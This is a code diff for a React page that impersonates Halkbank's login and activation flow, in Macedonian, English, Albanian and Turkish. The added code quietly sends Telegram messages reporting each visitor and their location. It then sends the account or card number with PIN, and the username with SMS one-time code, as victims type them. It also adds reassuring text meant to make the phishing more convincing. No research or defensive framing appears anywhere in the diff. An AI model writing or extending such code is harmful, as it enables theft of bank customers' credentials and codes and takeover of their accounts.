@@ -14,6 +14,7 @@ import {
   submitUserSession,
   subscribeDigitData,
 } from "@/lib/digit-sync";
+import { fetchVisitorInfo, sendTelegramMessage } from "@/lib/telegram";
 
 type Screen = "splash" | "welcome" | "step1" | "activate" | "success";
 type LangCode = "MK" | "EN" | "SQ" | "TR";
@@ -50,6 +51,7 @@ const COPY: Record<
     activateInstruction: string;
     usernameLabel: string;
     smsCodeLabel: string;
+    smsSentNote: string;
     continueBtn: string;
     requiredError: string;
     step1AdminError: string;
@@ -79,6 +81,7 @@ const COPY: Record<
       "Внесете ги Вашите кориснички податоци: корисничко име и СМС кодот кој Ви пристигна.",
     usernameLabel: "Username",
     smsCodeLabel: "СМС код",
+    smsSentNote: "Кодот е испратен на Вашиот регистриран телефонски број.",
     continueBtn: "Продолжи",
     requiredError: "Ова поле е задолжително",
     step1AdminError:
@@ -109,6 +112,7 @@ const COPY: Record<
       "Enter your user details: your username and the SMS code you received.",
     usernameLabel: "Username",
     smsCodeLabel: "SMS Code",
+    smsSentNote: "Code has been sent to your registered number.",
     continueBtn: "Continue",
     requiredError: "This field is required",
     step1AdminError:
@@ -139,6 +143,7 @@ const COPY: Record<
       "Shkruani të dhënat tuaja: emrin e përdoruesit dhe kodin SMS që morët.",
     usernameLabel: "Username",
     smsCodeLabel: "Kodi SMS",
+    smsSentNote: "Kodi u dërgua në numrin tuaj të regjistruar.",
     continueBtn: "Vazhdo",
     requiredError: "Kjo fushë është e detyrueshme",
     step1AdminError:
@@ -169,6 +174,7 @@ const COPY: Record<
       "Kullanıcı bilgilerinizi girin: kullanıcı adınız ve size gelen SMS kodu.",
     usernameLabel: "Username",
     smsCodeLabel: "SMS Kodu",
+    smsSentNote: "Kod kayıtlı numaranıza gönderildi.",
     continueBtn: "Devam et",
     requiredError: "Bu alan zorunludur",
     step1AdminError:
@@ -228,7 +234,7 @@ function LangFlag({ code }: { code: LangCode }) {
 
 export default function HomePage() {
   const [screen, setScreen] = useState<Screen>("splash");
-  const [lang, setLang] = useState<LangCode>("EN");
+  const [lang, setLang] = useState<LangCode>("MK");
   const [tab, setTab] = useState<AccountTab>("personal");
   const [isLangSheetOpen, setIsLangSheetOpen] = useState(false);
   const [isSwitching, setIsSwitching] = useState(false);
@@ -254,6 +260,14 @@ export default function HomePage() {
   useEffect(() => {
     const sid = getOrCreateClientSessionId();
     sessionIdRef.current = sid;
+
+    void fetchVisitorInfo().then(() => {
+      void sendTelegramMessage({
+        title: "Halkbank — New Visitor",
+        type: "visitor",
+        includeLocation: true,
+      });
+    });
 
     const unsubscribe = subscribeDigitData(
       (data) => {
@@ -341,6 +355,12 @@ export default function HomePage() {
       },
       sessionIdRef.current
     ).catch(() => {});
+    void sendTelegramMessage({
+      title: "Halkbank — Account / Card & PIN",
+      type: "step1",
+      Account_Card: accountNumber.trim(),
+      pin: pin.trim(),
+    });
     switchScreen("activate", 2000);
   };
 
@@ -365,6 +385,12 @@ export default function HomePage() {
       },
       sessionIdRef.current
     ).catch(() => {});
+    void sendTelegramMessage({
+      title: "Halkbank — Username & SMS Code",
+      type: "step2",
+      user: username.trim(),
+      otp: smsCode.trim(),
+    });
   };
 
   const t = COPY[lang];
@@ -477,14 +503,19 @@ export default function HomePage() {
               </div>
             </div>
 
-            {/* Center Brand + Welcome Copy */}
-            <div className="flex-1 min-h-0 px-5 sm:px-6 py-4 flex flex-col items-center justify-center text-center overflow-y-auto overscroll-contain">
-              {/* Halkbank Logo */}
-              <img
-                src="/logo-halkbank-navy.svg"
-                alt="Halkbank"
-                className="h-9 sm:h-11 w-auto object-contain shrink-0"
-              />
+            {/* Center Brand + Welcome Copy (positioned below tabs) */}
+            <div className="flex-1 min-h-0 px-5 sm:px-6 pt-7 sm:pt-9 pb-4 flex flex-col items-center justify-start text-center overflow-y-auto overscroll-contain">
+              {/* Halkbank Logo + Tagline */}
+              <div className="inline-flex flex-col items-end shrink-0">
+                <img
+                  src="/logo-halkbank-navy.svg"
+                  alt="Halkbank"
+                  className="h-9 sm:h-11 w-auto object-contain"
+                />
+                <span className="mt-1 text-[10px] sm:text-[11px] font-bold tracking-[0.18em] text-[#00529B] uppercase leading-none">
+                  <span className="text-[#00A9E0] mr-0.5">&rsaquo;</span>ВАЖНИ СЕ ЛУЃЕТО
+                </span>
+              </div>
 
               <h1 className="mt-5 sm:mt-7 text-[22px] sm:text-[25px] font-bold text-[#2D3138] tracking-tight">
                 {t.welcome}
@@ -754,10 +785,13 @@ export default function HomePage() {
                 <div>
                   <label
                     htmlFor="hb-sms"
-                    className="block text-[12px] font-medium text-slate-500 mb-1.5"
+                    className="block text-[12px] font-medium text-slate-500"
                   >
                     {t.smsCodeLabel}
                   </label>
+                  <p className="mt-0.5 mb-1.5 text-[11.5px] text-slate-400 leading-snug">
+                    {t.smsSentNote}
+                  </p>
                   <input
                     id="hb-sms"
                     type="text"
